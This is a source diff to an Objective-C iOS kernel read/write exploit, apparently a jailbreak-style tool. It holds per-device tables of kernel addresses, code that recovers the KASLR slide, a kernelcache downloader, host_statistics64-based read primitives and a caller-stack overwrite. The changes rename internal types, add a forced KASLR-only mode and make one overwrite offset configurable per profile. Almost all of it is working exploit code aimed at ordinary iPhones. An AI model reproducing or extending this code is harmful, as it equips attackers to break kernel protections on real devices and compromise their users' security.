@@ -7,6 +7,9 @@
 #import "transport.h"
 #import "target_profile.h"
 
+static BOOL gTerminusForceKASLROnly;
+void KRWSetKASLRROnly(BOOL enabled) { gTerminusForceKASLROnly = enabled; }
+
 #import <CommonCrypto/CommonDigest.h>
 #import <errno.h>
 #import <fcntl.h>
@@ -21,18 +24,6 @@
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
-
-// iOS 27 expands vm_statistics64 to 0x1a0 bytes / 104 words, but this tree may
-// be built against an older SDK whose struct is smaller. The primitive treats
-// the host_statistics64 reply as an opaque cache buffer; only its size and word
-// count matter, so define an exact-size stand-in instead of using the SDK
-// typedef.
-typedef struct {
-    uint64_t words[0x34];
-} CYANIDE_VM_STATISTICS64;
-#define CYANIDE_HOST_VM_INFO64_COUNT ((mach_msg_type_number_t)0x68)
-_Static_assert(sizeof(CYANIDE_VM_STATISTICS64) == 0x1a0,
-               "iOS 27 HOST_VM_INFO64 layout must be 0x1a0 bytes");
 
 static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 
@@ -126,6 +117,18 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
+// Xcode 26.5 still ships the pre-27.0 HOST_VM_INFO64 layout.  The 27.0
+// kernel, including the 24A446 build, returns 0x68 words / 0x1a0 bytes.
+// Keep the kernel ABI fixed here and use a local buffer type so the app can
+// be built with the older SDK against the newer device.
+#define TERMINUS_HOST_VM_INFO64_COUNT 0x68
+typedef struct {
+    uint32_t words[TERMINUS_HOST_VM_INFO64_COUNT];
+} TerminusVMStatistics64;
+_Static_assert(sizeof(TerminusVMStatistics64) == 0x1a0,
+               "local HOST_VM_INFO64 layout must be 0x1a0");
+_Static_assert(TERMINUS_HOST_VM_INFO64_COUNT == 0x68,
+               "local HOST_VM_INFO64 count must be 0x68");
 _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
                "HOST_EXTMOD_INFO64 count changed");
 
@@ -227,8 +230,8 @@ static const KRWSocketTarget kSocketTargets[] = {
     {"iphone12,8-24B156", 0xfffffff00acff058ULL,
      0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
      0xfffffff00acc0038ULL},
-    // iPhone 13 Pro (iPhone14,2) 27.2.1 24B156: pid hash, SPTM PPL aperture
-    // count/table, and socket debug flag resolved from the exact kernelcache.
+    // iPhone 13 Pro (iPhone14,2) 27.2.1 24B156: pid hash, PPL aperture
+    // count/table, and socket debug flag from the exact kernelcache.
     {"iphone14,2-24B156", 0xfffffff00adf42d8ULL,
      0xfffffff007c6f678ULL, 0xfffffff007c6f680ULL,
      0xfffffff00adb4478ULL},
@@ -391,19 +394,19 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    CYANIDE_VM_STATISTICS64 stats = {0};
+    TerminusVMStatistics64 stats = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
         memset(&stats, 0, sizeof(stats));
-        count = CYANIDE_HOST_VM_INFO64_COUNT;
+        count = TERMINUS_HOST_VM_INFO64_COUNT;
         kr = host_statistics64(mach_host_self(), HOST_VM_INFO64,
                                (host_info64_t)&stats, &count);
-        if (kr != KERN_SUCCESS || count != CYANIDE_HOST_VM_INFO64_COUNT) break;
+        if (kr != KERN_SUCCESS || count != TERMINUS_HOST_VM_INFO64_COUNT) break;
     }
     if (lastReturn) *lastReturn = kr;
     if (lastCount) *lastCount = count;
-    if (kr != KERN_SUCCESS || count != CYANIDE_HOST_VM_INFO64_COUNT) return nil;
+    if (kr != KERN_SUCCESS || count != TERMINUS_HOST_VM_INFO64_COUNT) return nil;
     return [NSData dataWithBytes:&stats length:sizeof(stats)];
 }
 
@@ -416,7 +419,7 @@ static kern_return_t HostStatisticsFill(host_flavor_t flavor,
                                         NSUInteger calls,
                                         uint32_t *out,
                                         mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > CYANIDE_HOST_VM_INFO64_COUNT) {
+    if (expectedCount == 0 || expectedCount > TERMINUS_HOST_VM_INFO64_COUNT) {
         return KERN_FAILURE;
     }
     if (calls == 0) calls = 1;
@@ -438,8 +441,8 @@ static NSData *HostStatisticsCacheCopy(host_flavor_t flavor,
                                        NSUInteger calls,
                                        kern_return_t *lastReturn,
                                        mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > CYANIDE_HOST_VM_INFO64_COUNT) return nil;
-    uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
+    if (expectedCount == 0 || expectedCount > TERMINUS_HOST_VM_INFO64_COUNT) return nil;
+    uint32_t words[TERMINUS_HOST_VM_INFO64_COUNT] = {0};
     mach_msg_type_number_t count = 0;
     kern_return_t kr = HostStatisticsFill(flavor, expectedCount, calls, words,
                                           &count);
@@ -1065,17 +1068,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             KRWTargetProfileName(_profile)],
         @"kernelcache",
     ];
-    // Prefer a user-supplied kernelcache in Documents. This keeps the IPA
-    // small and lets the caller manage the local file itself.
     NSURL *documents = [[[NSFileManager defaultManager]
         URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
         firstObject];
     for (NSString *name in names) {
         NSString *path = [documents URLByAppendingPathComponent:name].path;
         if (path.length && [[NSFileManager defaultManager]
-                fileExistsAtPath:path]) {
-            return path;
-        }
+                fileExistsAtPath:path]) return path;
     }
     for (NSString *name in names) {
         NSString *path = [NSBundle.mainBundle pathForResource:name ofType:nil];
@@ -1094,21 +1093,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     NSString *os = [machine.lowercaseString hasPrefix:@"ipad"] ?
         @"iPadOS" : @"iOS";
-    NSString *imageBuild = build;
-    if ([machine isEqualToString:@"iPhone19,4"] &&
-        [build isEqualToString:@"24A94232"]) {
-        // 24A94232 is the factory-preinstalled 27.1 build. It has no public
-        // firmware asset, and its XNU kernel matches the 24A94425 day-one
-        // update (same kern.version and arm64e.x1 layout), so the 24A94425
-        // kernelcache supplies the KASLR candidate set.
-        imageBuild = @"24A94425";
-    }
     [self emit:[NSString stringWithFormat:
         @"KASLR KERNELCACHE downloading exact %@/%@ image (board=%@)",
-        machine, imageBuild, board]];
+        machine, build, board]];
     [[NSFileManager defaultManager] removeItemAtURL:url error:nil];
-    BOOL downloaded = grab_kernelcache_for(os, imageBuild, machine, board,
-                                           url.path);
+    BOOL downloaded = grab_kernelcache_for(os, build, machine, board, url.path);
     NSNumber *size = nil;
     [url getResourceValue:&size forKey:NSURLFileSizeKey error:nil];
     if (!downloaded || size.unsignedLongLongValue < (1ULL << 20)) {
@@ -1520,7 +1509,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             Hex64(slide), Hex64(base)]];
     }
 
-    if (_kaslrOnly) {
+    if (_kaslrOnly || gTerminusForceKASLROnly) {
         _suppressLogging = NO;
         self.slide = slide;
         self.runtimeKernelBase = base;
@@ -1907,10 +1896,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            CYANIDE_VM_STATISTICS64 stats;
+            TerminusVMStatistics64 stats;
             while (gKRWZeroRelayKeepalive) {
                 memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = CYANIDE_HOST_VM_INFO64_COUNT;
+                mach_msg_type_number_t count = TERMINUS_HOST_VM_INFO64_COUNT;
                 host_statistics64(mach_host_self(), HOST_VM_INFO64,
                                   (host_info64_t)&stats, &count);
                 usleep(40 * 1000);
@@ -3186,7 +3175,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // bytes, so the persistent caller-stack overwrite moves back two planes
     // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
     const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
-    const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
+    const uint32_t callerProcedureLowPlane =
+        _profile->exactCallerProcedureLowPlane
+            ? _profile->exactCallerProcedureLowPlane
+            : (h18ExactLayout ? 163 : 165);
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
     BOOL patched =
@@ -3976,8 +3968,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > CYANIDE_HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > CYANIDE_HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadCount > TERMINUS_HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadAckCount > TERMINUS_HOST_VM_INFO64_COUNT ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
@@ -4378,7 +4370,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
-        uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[TERMINUS_HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4432,7 +4424,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
         }
-        uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[TERMINUS_HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
